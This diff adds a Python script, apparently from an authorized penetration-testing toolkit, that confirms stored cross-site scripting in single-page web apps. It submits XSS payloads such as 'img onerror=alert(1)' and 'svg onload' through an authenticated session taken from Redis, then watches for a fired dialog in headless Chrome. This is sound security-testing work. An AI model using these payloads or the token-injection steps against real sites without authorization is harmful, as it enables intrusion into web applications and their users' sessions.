@@ -1,0 +1,266 @@
+#!/usr/bin/env python3
+"""Headless STORED-XSS verifier (real browser execution).
+
+The server-reflection stored-XSS probe cannot confirm stored XSS on a single-page app:
+the stored content is rendered CLIENT-SIDE (Angular/React/Vue), so a canary never appears
+in the raw server HTML. This probe closes that gap — it
+
+  1. SUBMITS an alert payload to a storage endpoint using the run's AUTHENTICATED session
+     (bearer token / cookie harvested from Redis), then
+  2. opens the VIEW surface in a REAL headless Chrome *with that same session injected*
+     (the JWT is placed in both `localStorage.token` and a `token` cookie, the two places
+     SPA apps read it), with an ``alert``/``prompt``/``confirm`` hook installed via CDP
+     BEFORE any page script runs, then
+  3. reports ``stored_xss`` ONLY when the sink actually FIRES after render — a true
+     positive, never a reflection heuristic.
+
+Targets are supplied by the orchestrator (discovery-driven: mutable collections like
+reviews/feedbacks/comments and their render surfaces). Emits the shared {findings,trace}
+shape, is bounded, in-scope only, and fails SAFE to empty if the browser can't start.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import os
+import sys
+import time
+from urllib.parse import urlparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-stored-xss-verify-probe/1.0 (authorized assessment)"
+_REQ_TIMEOUT = 12
+MARKER = "VAPTSXSS_9c21"
+# Alert hook, installed before any page script runs; a fired dialog sets the flag.
+_HOOK = ("window.__vaptsxss=0;"
+         "['alert','prompt','confirm'].forEach(function(f){"
+         "  window[f]=function(){window.__vaptsxss=1;return true;};});")
+
+# Payloads that survive JSON/text storage and execute on render. One canary per run so a
+# fired sink is attributable to THIS probe.
+_PAYLOADS = [
+    '<img src=x onerror=alert(1)>',
+    '"><img src=x onerror=alert(1)>',
+    '<iframe src="javascript:alert(1)"></iframe>',
+    '<svg onload=alert(1)>',
+]
+
+
+def _redis_any_cookie(run_id: str) -> str:
+    if not run_id:
+        return ""
+    try:
+        import redis
+        r = redis.Redis(host=os.environ.get("VAPT_REDIS_HOST", "127.0.0.1"),
+                        port=int(os.environ.get("VAPT_REDIS_PORT", "6379")),
+                        decode_responses=True)
+        for slot in ("B", "C", "A"):
+            v = r.get(f"vapt:webcookie:{run_id}:{slot}")
+            if v:
+                return v
+    except Exception:
+        pass
+    return ""
+
+
+def _bearer_and_cookie(cookie: str) -> tuple[str, str, str]:
+    """From the stored cookie value, return (bearer_token, cookie_name, cookie_value)."""
+    if not cookie:
+        return "", "", ""
+    if cookie.startswith("Authorization=Bearer "):
+        tok = cookie.split("=", 1)[1].split(" ", 1)[1].strip()
+        return tok, "token", tok           # Juice-Shop-style: JWT also lives in cookie `token`
+    if "=" in cookie:
+        k, v = cookie.split("=", 1)
+        return (v if "." in v else ""), k, v
+    return "", "", ""
+
+
+def _session(cookie: str, insecure: bool):
+    s = requests.Session()
+    s.headers["User-Agent"] = _UA
+    s.verify = not insecure
+    tok, cname, cval = _bearer_and_cookie(cookie)
+    if tok:
+        s.headers["Authorization"] = f"Bearer {tok}"
+    if cname and cval:
+        s.cookies.set(cname, cval)
+    return s
+
+
+def _driver(insecure: bool):
+    try:
+        from selenium import webdriver
+        from selenium.webdriver.chrome.options import Options
+        from selenium.webdriver.chrome.service import Service
+    except Exception:
+        return None
+    opts = Options()
+    for a in ("--headless=new", "--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage",
+              "--window-size=1280,900", "--disable-extensions", "--mute-audio"):
+        opts.add_argument(a)
+    if insecure:
+        opts.add_argument("--ignore-certificate-errors")
+    opts.set_capability("unhandledPromptBehavior", "ignore")
+    bro = os.environ.get("VAPT_CHROME_BIN", "")
+    drv = os.environ.get("VAPT_CHROMEDRIVER_BIN", "")
+    if not (bro and drv):
+        try:
+            from selenium.webdriver.common.selenium_manager import SeleniumManager
+            paths = SeleniumManager().binary_paths(
+                ["--driver", "chromedriver", "--browser-version", "stable"])
+            drv = drv or paths.get("driver_path", "")
+            bro = bro or paths.get("browser_path", "")
+        except Exception:
+            pass
+    if bro and os.path.exists(bro):
+        opts.binary_location = bro
+    try:
+        if drv and os.path.exists(drv):
+            return webdriver.Chrome(service=Service(drv), options=opts)
+        return webdriver.Chrome(options=opts)
+    except Exception:
+        return None
+
+
+def _parse_extras(s: str) -> dict:
+    out: dict[str, str] = {}
+    for pair in (s or "").replace("&", ",").split(","):
+        if "=" in pair:
+            k, v = pair.split("=", 1)
+            if k.strip():
+                out[k.strip()] = v.strip()
+    return out
+
+
+def _submit(sess, post_url, param, payload, extras, json_mode, trace) -> bool:
+    body = dict(extras)
+    body[param] = payload
+    try:
+        if json_mode:
+            r = sess.post(post_url, json=body, timeout=_REQ_TIMEOUT, allow_redirects=False)
+        else:
+            r = sess.post(post_url, data=body, timeout=_REQ_TIMEOUT, allow_redirects=False)
+    except Exception as e:
+        trace.append({"phase": "submit", "url": post_url[:100], "error": str(e)[:120]})
+        return False
+    trace.append({"phase": "submit", "url": post_url[:100], "param": param,
+                  "status": r.status_code})
+    return 200 <= r.status_code < 400
+
+
+def _inject_session_and_render(driver, origin, view_url, cookie, budget, trace) -> bool:
+    """Open the view surface authenticated, with the alert hook installed, and poll for a
+    fired sink after client-side render."""
+    if budget[0] <= 0:
+        return False
+    budget[0] -= 1
+    tok, cname, cval = _bearer_and_cookie(cookie)
+    try:
+        driver.execute_cdp_cmd("Page.addScriptToEvaluateOnNewDocument", {"source": _HOOK})
+    except Exception:
+        pass
+    # Land on the origin first so localStorage/cookie writes apply to the right domain.
+    try:
+        driver.get(origin)
+    except Exception:
+        pass
+    if tok:
+        try:
+            driver.execute_script("try{localStorage.setItem('token', arguments[0]);}catch(e){}", tok)
+        except Exception:
+            pass
+    if cname and cval:
+        try:
+            driver.add_cookie({"name": cname, "value": cval})
+        except Exception:
+            pass
+    try:
+        driver.get(view_url)
+    except Exception:
+        pass
+    fired = False
+    deadline = time.time() + 3.5
+    while time.time() < deadline:
+        try:
+            if bool(driver.execute_script("return window.__vaptsxss===1")):
+                fired = True
+                break
+        except Exception:
+            try:
+                driver.switch_to.alert.accept()
+                fired = True
+                break
+            except Exception:
+                pass
+        time.sleep(0.4)
+    trace.append({"phase": "render", "url": view_url[:120], "fired": fired})
+    return fired
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser(description="Headless stored-XSS verifier")
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--post-url", required=True, help="storage endpoint (POST)")
+    ap.add_argument("--view-url", required=True, help="render surface (client-side view)")
+    ap.add_argument("--param", required=True, help="field carrying the payload")
+    ap.add_argument("--data", default="", help="extra body fields k=v[&k=v]")
+    ap.add_argument("--content-type", default="form", choices=["form", "json"])
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+
+    host = urlparse(args.target if "://" in args.target else "//" + args.target).hostname or args.target
+    post_url, view_url = args.post_url.strip(), args.view_url.strip()
+    for u in (post_url, view_url):
+        if not u.lower().startswith(("http://", "https://")) or (urlparse(u).hostname or "") != host:
+            print(json.dumps({"findings": [], "trace": [], "note": f"off-scope url: {u[:80]}"}))
+            return 0
+
+    cookie = _redis_any_cookie(os.environ.get("VAPT_RUN_ID", "").strip())
+    extras = _parse_extras(args.data)
+    json_mode = args.content_type == "json"
+    origin = f"{urlparse(view_url).scheme}://{urlparse(view_url).netloc}"
+
+    driver = _driver(args.insecure)
+    if driver is None:
+        print(json.dumps({"findings": [], "trace": [],
+                          "note": "headless browser unavailable; stored-XSS verify skipped"}))
+        return 0
+
+    findings, trace = [], []
+    budget = [8]
+    sess = _session(cookie, args.insecure)
+    try:
+        for payload in _PAYLOADS:
+            if budget[0] <= 0:
+                break
+            if not _submit(sess, post_url, args.param, payload, extras, json_mode, trace):
+                continue
+            if _inject_session_and_render(driver, origin, view_url, cookie, budget, trace):
+                findings.append({
+                    "type": "stored_xss", "severity": "high",
+                    "url": view_url[:300], "param": args.param, "confirmed": True,
+                    "evidence": (f"stored payload executed in headless Chrome: submitted "
+                                 f"{payload!r} to {post_url} via '{args.param}', the "
+                                 f"alert/prompt/confirm sink fired when {view_url} rendered "
+                                 f"it client-side (authenticated session)."),
+                })
+                break
+    finally:
+        try:
+            driver.quit()
+        except Exception:
+            pass
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "budget_used": 8 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
